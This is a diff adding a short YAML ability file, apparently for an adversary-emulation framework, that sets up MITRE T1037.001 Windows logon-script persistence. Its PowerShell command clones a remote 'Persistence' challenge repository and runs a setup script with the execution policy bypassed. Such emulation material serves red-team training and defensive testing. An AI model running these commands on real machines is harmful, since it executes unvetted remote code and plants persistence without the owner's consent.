@@ -1,0 +1,16 @@
+id: t1037-001-logon-script-windows
+name: T1037.001 Logon Script (Windows) Setup
+description: Assigns a malicious logon script for persistence via T1037.001
+tactic: persistence
+technique_id: T1037
+technique_name: Boot/Logon Initialization Scripts
+sub_technique: "Logon Script (Windows)"
+tag: "mitre"
+executors:
+  - name: psh
+    platform: windows
+    command: |
+      if (-not (Test-Path "C:\Temp\PE-challenges")) { git clone https://github.com/hacktifytechnologies/Persistence "C:\Temp\PE-challenges" } else { git -C "C:\Temp\PE-challenges" pull --quiet }
+      powershell -ExecutionPolicy Bypass -File "C:\Temp\PE-challenges\T1037.001-Logon_Script_Windows\setup.ps1"
+    payloads: []
+    parsers: []
